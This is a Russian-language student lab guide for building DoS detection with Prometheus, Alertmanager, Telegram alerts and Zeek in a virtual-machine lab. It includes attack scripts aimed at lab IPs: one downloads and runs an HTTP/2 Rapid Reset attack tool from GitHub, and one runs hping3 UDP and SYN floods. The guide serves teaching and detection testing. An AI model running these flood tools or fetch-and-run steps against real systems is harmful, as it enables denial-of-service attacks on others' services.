@@ -1,0 +1,440 @@
+# Гайд по выполнению ПЗ №4 — Alertmanager + Zeek + DoS-оповещения
+
+Данные (шифр 005 → третья цифра **5**, фамилия **Krivonosov**):
+
+| ВМ | IP |
+|---|---|
+| Krivonosov Router | 192.168.25.252 |
+| Krivonosov server (Nginx+Prometheus) | 192.168.25.250 |
+| Krivonosov Ubuntu (атакующая) | 192.168.25.10–20 (DHCP) |
+
+Всё выполняется на **`Krivonosov server`**, кроме отправки атак (с `Krivonosov Ubuntu`) и создания Telegram-бота (с телефона/ПК — это принципиально ручной шаг, Telegram API не даёт создать бота скриптом без живого диалога с BotFather).
+
+---
+
+## Шаг 1. Telegram-бот и канал (GUI, только руками)
+
+Это невозможно автоматизировать скриптом на ВМ — делаем в приложении Telegram **на хосте**:
+
+1. Открой Telegram → в поиске найди `@BotFather` → нажми **Start**.
+2. Отправь команду `/newbot`.
+3. На вопрос "name" введи, например: `Krivonosov Alert Bot`.
+4. На вопрос "username" введи имя, заканчивающееся на `bot`, например: `krivonosov_alert_bot`.
+5. BotFather пришлёт токен вида `834xxxxxxx:AAxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxZA` — скопируй и сохрани его, он понадобится в конфиге.
+6. Создай канал/группу: значок **✏️ (создать)** → **New Group** → назови `KrivonosovAlerts` → добавь в участники своего бота (вставь его username в поиск участников) → создай.
+7. Сделай бота администратором группы: откройте группу → название группы вверху → **Administrators** → **Add Admin** → выбери бота → Done.
+8. Отправь в группу любое сообщение (например "старт"), чтобы у бота появилось событие.
+9. В браузере на хосте открой:
+```
+https://api.telegram.org/bot<ТВОЙ_ТОКЕН>/getUpdates
+```
+10. В JSON-ответе найди блок `my_chat_member` → `chat` → `id`. Это отрицательное число вида `-451234567` — это твой `chat_id`. Сохрани и токен, и chat_id, они пойдут в скрипт ниже.
+
+---
+
+## Шаг 2. Установка Alertmanager + правила HTTP flood (скрипт на `Krivonosov server`)
+
+Подставь свои `BOT_TOKEN` и `CHAT_ID` в начало скрипта.
+
+```bash
+cat > setup_alertmanager.sh << 'SCRIPT_EOF'
+#!/usr/bin/env bash
+set -e
+
+# === ПОДСТАВЬ СВОИ ЗНАЧЕНИЯ ===
+BOT_TOKEN="СЮДА_ТОКЕН_БОТА"
+CHAT_ID="СЮДА_CHAT_ID"
+MONITOR_LABEL="Krivonosov-project"
+# ==============================
+
+echo ">>> 1. Скачивание Alertmanager"
+cd /tmp
+wget -q https://github.com/prometheus/alertmanager/releases/download/v0.27.0/alertmanager-0.27.0.linux-amd64.tar.gz
+tar xzf alertmanager-0.27.0.linux-amd64.tar.gz
+sudo mv -f alertmanager-0.27.0.linux-amd64/alertmanager /usr/local/bin/
+sudo mv -f alertmanager-0.27.0.linux-amd64/amtool /usr/local/bin/
+
+echo ">>> 2. Конфигурация /etc/alertmanager/alertmanager.yml"
+sudo mkdir -p /etc/alertmanager
+sudo tee /etc/alertmanager/alertmanager.yml > /dev/null << EOF
+global:
+route:
+  group_by: ['alertname']
+  group_wait: 3s
+  group_interval: 5s
+  repeat_interval: 1h
+  receiver: 'telegram'
+receivers:
+- name: 'telegram'
+  telegram_configs:
+  - bot_token: '${BOT_TOKEN}'
+    api_url: 'https://api.telegram.org'
+    chat_id: ${CHAT_ID}
+    parse_mode: 'HTML'
+EOF
+
+echo ">>> 3. systemd service для Alertmanager"
+sudo tee /etc/systemd/system/alertmanager.service > /dev/null << EOF
+[Unit]
+Description=Alertmanager Server Service
+Wants=network-online.target
+After=network-online.target
+
+[Service]
+User=root
+Group=root
+Type=simple
+ExecStart=/usr/local/bin/alertmanager \\
+  --config.file /etc/alertmanager/alertmanager.yml \\
+  --web.external-url=http://127.0.0.1:9093
+
+[Install]
+WantedBy=multi-user.target
+EOF
+
+sudo systemctl daemon-reload
+sudo systemctl enable alertmanager
+sudo systemctl start alertmanager
+
+echo ">>> 4. Добавляем раздел alerting + rule_files в prometheus.yml"
+sudo cp /etc/prometheus/prometheus.yml /etc/prometheus/prometheus.yml.bak
+
+sudo tee /etc/prometheus/prometheus.yml > /dev/null << EOF
+global:
+  scrape_interval: 1s
+  evaluation_interval: 1s
+  scrape_timeout: 1s
+  external_labels:
+    monitor: '${MONITOR_LABEL}'
+alerting:
+  alertmanagers:
+    - static_configs:
+        - targets: ['localhost:9093']
+rule_files:
+    - alert.rules.yml
+
+scrape_configs:
+  - job_name: "nginx"
+    static_configs:
+      - targets: ["127.0.0.1:9114"]
+    metrics_path: "/metrics"
+    scrape_interval: 1s
+EOF
+
+echo ">>> 5. Файл правил alert.rules.yml (пока только HttpFlood)"
+sudo tee /etc/prometheus/alert.rules.yml > /dev/null << 'EOF'
+groups:
+- name: HTTPflood
+  rules:
+  - alert: HttpFlood
+    expr: increase(nginx_http_requests_total[10s]) > 200
+    labels:
+      severity: critical
+    annotations:
+      summary: "High HTTP request rate detected"
+EOF
+
+sudo chown prometheus:prometheus /etc/prometheus/alert.rules.yml /etc/prometheus/prometheus.yml
+
+echo ">>> 6. Перезапуск Prometheus"
+sudo systemctl restart prometheus
+
+echo ">>> 7. Открываем порт Alertmanager в ufw (если активен)"
+if sudo ufw status | grep -q "Status: active"; then
+    sudo ufw allow 9093/tcp
+fi
+
+echo ">>> ГОТОВО. Проверка:"
+sleep 2
+sudo systemctl status alertmanager --no-pager
+curl -s http://127.0.0.1:9093/api/v2/status | head -c 300
+echo
+sudo systemctl is-enabled alertmanager prometheus
+SCRIPT_EOF
+
+chmod +x setup_alertmanager.sh
+./setup_alertmanager.sh
+```
+
+**Персистентность:** `systemctl enable alertmanager` + `enable prometheus` (уже было сделано в ПЗ3) — оба сервиса автозапускаются при ребуте, доп. действий не нужно. `ufw allow` persist'ится автоматически.
+
+### Проверка п.4 отчёта (скриншоты/вывод команд)
+```bash
+sudo systemctl status alertmanager
+```
+Открой в браузере `http://192.168.25.250:9093` (или через проброс порта в NatNetwork, аналогично ПЗ3 — добавь правило для порта `9093` тем же способом через **File → Preferences → Network → NAT Networks → Port Forwarding**).
+
+### Проверка п.5 — вызов алерта вручную для теста
+```bash
+for i in {1..300}; do curl -s https://192.168.25.250/ -k > /dev/null; done
+```
+Открой Prometheus `http://192.168.25.250:9090/alerts` — должен появиться `HttpFlood` со статусом **FIRING**. В Telegram-канале должно прийти сообщение от бота — скриншот для отчёта (аналог рис. 4.10–4.12).
+
+---
+
+## Шаг 3. Реализация и мониторинг атаки HTTP/2 Rapid Reset (п.6)
+
+Это уже делалось в ПЗ3 — просто повтори с `Krivonosov Ubuntu`:
+
+```bash
+./run_attack.sh   # тот же скрипт из ПЗ3, если сохранился
+```
+Если файлов нет — повтори их скачивание:
+```bash
+cat > run_attack.sh << 'SCRIPT_EOF'
+#!/usr/bin/env bash
+set -e
+TARGET="https://192.168.25.250:443"
+REQUESTS=1000
+wget -q -O rapidresetclient https://github.com/Millen93/HTTP-2.0-Rapid-Reset-Attack-Laboratory/raw/main/dos_script/rapidresetclient
+chmod +x rapidresetclient
+wget -q -O attack.sh https://raw.githubusercontent.com/Millen93/HTTP-2.0-Rapid-Reset-Attack-Laboratory/main/dos_script/attack.sh
+chmod +x attack.sh
+./attack.sh -u "${TARGET}" -r ${REQUESTS}
+SCRIPT_EOF
+chmod +x run_attack.sh
+./run_attack.sh
+```
+Проверь `http://192.168.25.250:9090/alerts` и Telegram-канал — должен сработать `HttpFlood`, сделай скриншоты.
+
+---
+
+## Шаг 4. Установка Zeek (скрипт на `Krivonosov server`)
+
+```bash
+cat > setup_zeek.sh << 'SCRIPT_EOF'
+#!/usr/bin/env bash
+set -e
+
+echo ">>> 1. Определяем имя сетевого интерфейса"
+IFACE=$(ip -o -4 route show to default | awk '{print $5}')
+echo "Используемый интерфейс: ${IFACE}"
+
+echo ">>> 2. Репозиторий Zeek"
+echo 'deb http://download.opensuse.org/repositories/security:/zeek/xUbuntu_22.04/ /' | sudo tee /etc/apt/sources.list.d/security:zeek.list
+curl -fsSL https://download.opensuse.org/repositories/security:zeek/xUbuntu_22.04/Release.key | sudo gpg --dearmor | sudo tee /etc/apt/trusted.gpg.d/security_zeek.gpg > /dev/null
+
+echo ">>> 3. Установка"
+sudo apt update
+sudo apt install -y zeek
+
+echo ">>> 4. Переменные среды (запись в /etc/profile.d — переживает ребут и работает для ВСЕХ пользователей, в отличие от ~/.bashrc)"
+sudo tee /etc/profile.d/zeek.sh > /dev/null << EOF
+export PATH=/opt/zeek/bin:\$PATH
+export PREF=/opt/zeek
+export BROKER_METRICS_PORT=4242
+EOF
+sudo chmod +x /etc/profile.d/zeek.sh
+source /etc/profile.d/zeek.sh
+echo 'PATH=/opt/zeek/bin:$PATH PREF=/opt/zeek BROKER_METRICS_PORT=4242' >> ~/.bashrc
+
+echo ">>> 5. node.cfg с автоопределённым интерфейсом"
+sudo tee /opt/zeek/etc/node.cfg > /dev/null << EOF
+[zeek]
+type=standalone
+host=localhost
+interface=${IFACE}
+EOF
+
+echo ">>> 6. Установка пакетов через zkg (автоматическое подтверждение 'yes')"
+yes | /opt/zeek/bin/zkg install ncsa/bro-simple-scan zeek-notice-telegram
+
+echo ">>> 7. Подключение пакетов в local.zeek"
+echo "@load packages" | sudo tee -a /opt/zeek/share/zeek/site/local.zeek
+sudo sed -i "s|&default=0/unknown|\&default=1234/tcp|" /opt/zeek/share/zeek/base/frameworks/cluster/main.zeek
+
+echo ">>> 8. Применение конфигурации"
+sudo /opt/zeek/bin/zeekctl install
+
+echo ">>> 9. systemd unit"
+sudo tee /etc/systemd/system/zeek.service > /dev/null << EOF
+[Unit]
+Description=zeek network analysis engine
+
+[Service]
+Type=forking
+PIDFile=/opt/zeek/spool/zeek/.pid
+Environment="BROKER_METRICS_PORT=4242"
+ExecStart=/opt/zeek/bin/zeekctl start
+ExecStop=/opt/zeek/bin/zeekctl stop
+
+[Install]
+WantedBy=multi-user.target
+EOF
+
+sudo systemctl daemon-reload
+sudo systemctl enable zeek
+sudo systemctl start zeek
+
+echo ">>> 10. Открываем порт метрик Zeek в ufw (если активен)"
+if sudo ufw status | grep -q "Status: active"; then
+    sudo ufw allow 4242/tcp
+fi
+
+echo ">>> ГОТОВО. Проверка:"
+sleep 3
+sudo systemctl status zeek --no-pager
+curl -s http://127.0.0.1:4242/metrics | grep zeek_active_sessions
+SCRIPT_EOF
+
+chmod +x setup_zeek.sh
+./setup_zeek.sh
+```
+
+**Важный момент про персистентность**: в методичке переменные PATH пишутся в `~/.bashrc` — это сработает только для интерактивных сессий конкретного пользователя после перелогина. Я продублировал экспорт в `/etc/profile.d/zeek.sh` — этот файл подхватывается при логине **любым** пользователем и **не теряется** при перезагрузке. `systemctl enable zeek` обеспечивает автозапуск самого сервиса.
+
+Скриншоты для отчёта (п.8):
+```bash
+sudo systemctl status zeek
+curl http://127.0.0.1:4242/metrics
+```
+
+---
+
+## Шаг 5. Правила отслеживания UDP/TCP flood (п.9)
+
+Добавляем Zeek как источник метрик в Prometheus и дописываем правила:
+
+```bash
+cat > setup_dos_rules.sh << 'SCRIPT_EOF'
+#!/usr/bin/env bash
+set -e
+
+echo ">>> 1. Добавляем job 'zeek' в prometheus.yml"
+sudo cp /etc/prometheus/prometheus.yml /etc/prometheus/prometheus.yml.bak2
+
+sudo tee /etc/prometheus/prometheus.yml > /dev/null << 'EOF'
+global:
+  scrape_interval: 1s
+  evaluation_interval: 1s
+  scrape_timeout: 1s
+  external_labels:
+    monitor: 'Krivonosov-project'
+alerting:
+  alertmanagers:
+    - static_configs:
+        - targets: ['localhost:9093']
+rule_files:
+    - alert.rules.yml
+
+scrape_configs:
+  - job_name: "nginx"
+    static_configs:
+      - targets: ["127.0.0.1:9114"]
+    metrics_path: "/metrics"
+    scrape_interval: 1s
+  - job_name: "zeek"
+    metrics_path: "/metrics"
+    scheme: http
+    static_configs:
+      - targets: ["127.0.0.1:4242"]
+EOF
+
+echo ">>> 2. Полный набор правил: HTTP + UDP + TCP flood"
+sudo tee /etc/prometheus/alert.rules.yml > /dev/null << 'EOF'
+groups:
+- name: HTTPflood
+  rules:
+  - alert: HttpFlood
+    expr: increase(nginx_http_requests_total[10s]) > 200
+    labels:
+      severity: critical
+    annotations:
+      summary: "High HTTP request rate detected"
+- name: UDPflood
+  rules:
+  - alert: UdpFlood
+    expr: irate(zeek_active_sessions{protocol="udp"}[10s]) > 7000
+    labels:
+      severity: critical
+    annotations:
+      summary: "High UDP request rate detected"
+- name: TCPflood
+  rules:
+  - alert: TcpFlood
+    expr: irate(zeek_active_sessions{protocol="tcp"}[10s]) > 7000
+    labels:
+      severity: critical
+    annotations:
+      summary: "High TCP request rate detected"
+EOF
+
+sudo chown prometheus:prometheus /etc/prometheus/prometheus.yml /etc/prometheus/alert.rules.yml
+
+echo ">>> 3. Проверка синтаксиса конфигов"
+/usr/local/bin/promtool check config /etc/prometheus/prometheus.yml
+/usr/local/bin/promtool check rules /etc/prometheus/alert.rules.yml
+
+echo ">>> 4. Перезапуск Prometheus"
+sudo systemctl restart prometheus
+sleep 3
+sudo systemctl status prometheus --no-pager
+SCRIPT_EOF
+
+chmod +x setup_dos_rules.sh
+./setup_dos_rules.sh
+```
+
+> ⚠️ Пороги `> 7000` в правилах — из методички, рассчитаны под конкретное железо авторов. Если во время атаки алерт не сработает (слишком мало ресурсов у твоей ВМ) — снизь порог, например, до `> 500`, и перезапусти Prometheus: `sudo systemctl restart prometheus`.
+
+---
+
+## Шаг 6. Реализация атак UDP flood и TCP (SYN) flood — с `Krivonosov Ubuntu`
+
+```bash
+cat > run_floods.sh << 'SCRIPT_EOF'
+#!/usr/bin/env bash
+set -e
+
+TARGET="192.168.25.250"
+
+echo ">>> Установка hping3 (если не установлен)"
+sudo apt install -y hping3
+
+echo ">>> UDP flood на порт 80, 15 секунд"
+sudo timeout 15 hping3 -2 --flood -p 80 ${TARGET} || true
+
+echo ">>> Пауза 5 секунд перед следующей атакой"
+sleep 5
+
+echo ">>> SYN (TCP) flood на порт 443, 15 секунд"
+sudo timeout 15 hping3 --syn --flood -p 443 ${TARGET} || true
+
+echo ">>> Атаки завершены"
+SCRIPT_EOF
+
+chmod +x run_floods.sh
+./run_floods.sh
+```
+
+Пока скрипт работает (или сразу после), на `Krivonosov server` / через браузер открой:
+
+```
+http://192.168.25.250:9090/graph
+```
+Введи запрос:
+```
+irate(zeek_active_sessions{protocol="udp"}[10s])
+```
+и отдельно
+```
+irate(zeek_active_sessions{protocol="tcp"}[10s])
+```
+→ **Execute** → вкладка **Graph** → скриншот всплеска (аналог рис. 4.19).
+
+Затем проверь:
+```
+http://192.168.25.250:9090/alerts
+```
+Должны засветиться `UdpFlood` и `TcpFlood` в статусе **FIRING**, и прийти уведомления в Telegram-канал — скриншоты для отчёта.
+
+---
+
+## Чеклист отчёта (п.4.3 методички)
+
+1. Цель работы.
+2. По каждому пункту 2–9 задания — скриншоты/вывод команд из шагов 1–6 выше.
+3. Вывод по работе — пара предложений про то, как связка Prometheus + Alertmanager + Zeek позволяет в реальном времени детектировать HTTP/UDP/TCP flood и мгновенно оповещать через Telegram.
+4. Ответы на контрольные вопросы 1–9 (теория из раздела 4.1 методички).
+
+Если на каком-то из шагов алерт не триггерится — первым делом проверяй `promtool check rules`, затем смотри реальные значения метрик через `http://192.168.25.250:9090/graph` (без `irate`/`increase`, просто `zeek_active_sessions`), чтобы понять, нужно ли понижать порог в `alert.rules.yml`.
